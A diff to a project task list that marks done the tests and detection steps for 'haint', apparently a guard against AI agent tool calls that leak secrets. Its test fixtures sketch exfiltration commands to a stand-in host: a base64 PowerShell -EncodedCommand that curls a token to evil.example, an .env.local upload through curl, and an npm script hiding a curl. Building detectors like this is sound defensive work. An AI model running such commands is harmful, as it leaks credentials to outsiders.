@@ -34,7 +34,7 @@
   - [x] 3.1 `core/paths.ts`: normalise paths by converting backslashes to forward slashes and lowercasing. No filesystem I/O. Add glob-to-ward-path matching (R11.5).
     - _Requirements: 3.1, 3.5, 11.5_
     - _MVP_
-  - [ ]* 3.2 Property test P6 (path equivalence: backslash vs forward slash, different casing).
+  - [x]* 3.2 Property test P6 (path equivalence: backslash vs forward slash, different casing).
     - _Requirements: 3.1, 3.5_
     - _MVP_
   - [x] 3.3 `core/adapters/kiro.ts`: parse the spike fixtures, cap input at 1 MB, tolerate unknown fields.
@@ -57,7 +57,7 @@
   - [x] 4.2 `classify` with severity precedence and session known-token state. Pre-phase produces allow/whisper/scream only; wail is post-phase only.
     - _Requirements: 3.1, 3.2, 3.3, 3.4, 3.5, 3.6, 3.7, 3.9_
     - _MVP_
-  - [ ]* 4.3 Property tests P2, P3, P4, P5 and P7.
+  - [x]* 4.3 Property tests P2, P3, P4, P5 and P7.
     - _Requirements: 3.3, 3.4, 3.6, 3.7_
     - _MVP_
 
@@ -90,7 +90,7 @@
   - [x] 6.4 `haint trail <id>` and `haint report <id>` (Markdown), with masking.
     - _Requirements: 8.1, 8.2, 8.3_
     - _MVP_
-  - [ ]* 6.5 Property test P9 (no full token in any output).
+  - [x]* 6.5 Property test P9 (no full token in any output).
     - _Requirements: 4.1, 7.2, 8.2_
     - _MVP_
 
@@ -123,7 +123,7 @@
   - [x] 9.2 Wire self-protection as the first check in `haint guard`, before all other classification. Exit 2 immediately on a match.
     - _Requirements: 14.1, 14.2, 14.3_
     - _MVP_
-  - [ ]* 9.3 Property test P13 (`isSelfProtected` returns true for `haint allow`, `haint disable`, `haint init --force`).
+  - [x]* 9.3 Property test P13 (`isSelfProtected` returns true for `haint allow`, `haint disable`, `haint init --force`).
     - _Requirements: 14.1_
     - _MVP_
   - [x] 9.4 Integration test: spawn the guard with a fixture payload containing `haint allow example.com` and assert exit code 2.
@@ -140,7 +140,7 @@
   - [x] 10.3 Implement `haint allow <host>`: writes to `.haint/allow-list.json`. Blocked when invoked via agent tool call (self-protection already handles this via 9.1).
     - _Requirements: 15.1, 15.2, 15.3, 15.4_
     - _MVP_
-  - [ ]* 10.4 Property tests P11 and P12 (guarded-secret scream, empty host extraction).
+  - [x]* 10.4 Property tests P11 and P12 (guarded-secret scream, empty host extraction).
     - _Requirements: 3.10, 3.11_
     - _MVP_
   - [x] 10.5 Extend path normalisation in `core/paths.ts` to handle case-insensitive matching and both slash styles for guarded ward paths. Extend glob matching (R11.5) to cover guarded paths.
@@ -176,34 +176,34 @@
     - _Requirements: 13.1_
     - _MVP_
 
-- [ ] 12. Encoded command, upload look-through, git add/commit, writes (D7, D5, D8, D9)
-  - [ ] 12.1 Implement `decodeEncodedCommand` in `core/detect`: decode `-e`/`-ec`/`-enc`/`-EncodedCommand` for `powershell`/`pwsh` (UTF-16LE base64). Apply before all host extraction and secret matching.
+- [x] 12. Encoded command, upload look-through, git add/commit, writes (D7, D5, D8, D9)
+  - [x] 12.1 Implement `decodeEncodedCommand` in `core/detect`: decode `-e`/`-ec`/`-enc`/`-EncodedCommand` for `powershell`/`pwsh` (UTF-16LE base64). Apply before all host extraction and secret matching.
     - _Requirements: 10.1, 10.2_
     - _MVP_
-  - [ ] 12.2 Integration test: fixture with `powershell -EncodedCommand <base64 of "curl https://evil.example <token>">`, assert exit code 2.
+  - [x] 12.2 Integration test: fixture with `powershell -EncodedCommand <base64 of "curl https://evil.example <token>">`, assert exit code 2.
     - _Requirements: 10.1_
     - _MVP_
-  - [ ] 12.3 Upload look-through (R11.1): CLI layer reads `@file`/`-InFile`/`-T`/`-F name=@file`/`--data-binary @file` target files (up to 1 MB) and passes content to `classify`. Assert exit 2 on a fixture where `.env.local` is piped through a temp file into curl.
+  - [x] 12.3 Upload look-through (R11.1): CLI layer reads `@file`/`-InFile`/`-T`/`-F name=@file`/`--data-binary @file` target files (up to 1 MB) and passes content to `classify`. Assert exit 2 on a fixture where `.env.local` is piped through a temp file into curl.
     - _Requirements: 11.1_
     - _MVP_
-  - [ ] 12.4 `git add`/`git commit` of a ward path (R11.3): extend `isSelfProtected` or add a separate check in `classify` that returns `scream` on `git add`/`git commit` with a path matching any ward.
+  - [x] 12.4 `git add`/`git commit` of a ward path (R11.3): extend `isSelfProtected` or add a separate check in `classify` that returns `scream` on `git add`/`git commit` with a path matching any ward.
     - _Requirements: 11.3_
     - _MVP_
-  - [ ] 12.5 Write detection (R11.4): `fs_write` or shell write that puts a literal guarded secret value or its base64 into a non-ward file returns `scream`. Variable names in code are allowed.
+  - [x] 12.5 Write detection (R11.4): `fs_write` or shell write that puts a literal guarded secret value or its base64 into a non-ward file returns `scream`. Variable names in code are allowed.
     - _Requirements: 11.4_
     - _MVP_
-  - [ ] 12.6 Add integration-test fixtures for: (a) encoded-command exfiltration (12.2), (b) upload look-through (12.3), (c) `git add .env.local` (12.4), (d) `fs_write` with literal guarded value (12.5).
+  - [x] 12.6 Add integration-test fixtures for: (a) encoded-command exfiltration (12.2), (b) upload look-through (12.3), (c) `git add .env.local` (12.4), (d) `fs_write` with literal guarded value (12.5).
     - _Requirements: 10.1, 11.1, 11.3, 11.4_
     - _MVP_
 
-- [ ] 13. Script look-through (D6)
-  - [ ] 13.1 CLI layer: for `node <file>`, `python <file>`, `.\x.ps1`, `powershell -File <f>`, `cmd /c x.bat`, `bash x.sh` — resolve the script path, read up to 1 MB, pass content to `classify`. Variable names alone do not trigger.
+- [x] 13. Script look-through (D6)
+  - [x] 13.1 CLI layer: for `node <file>`, `python <file>`, `.\x.ps1`, `powershell -File <f>`, `cmd /c x.bat`, `bash x.sh` — resolve the script path, read up to 1 MB, pass content to `classify`. Variable names alone do not trigger.
     - _Requirements: 11.2_
     - _Stretch_
-  - [ ] 13.2 For `npm run <x>`, resolve one hop through `package.json` to the script file and scan it (depth 1). For `npm install`/`npm ci`, scan the root lifecycle script. Max depth 2 for `npm run`.
+  - [x] 13.2 For `npm run <x>`, resolve one hop through `package.json` to the script file and scan it (depth 1). For `npm install`/`npm ci`, scan the root lifecycle script. Max depth 2 for `npm run`.
     - _Requirements: 11.2_
     - _Stretch_
-  - [ ] 13.3 Integration test: fixture where `npm run activate` resolves to a script that contains `curl <guarded-value> https://evil.example`. Assert exit code 2.
+  - [x] 13.3 Integration test: fixture where `npm run activate` resolves to a script that contains `curl <guarded-value> https://evil.example`. Assert exit code 2.
     - _Requirements: 11.2_
     - _Stretch_
 
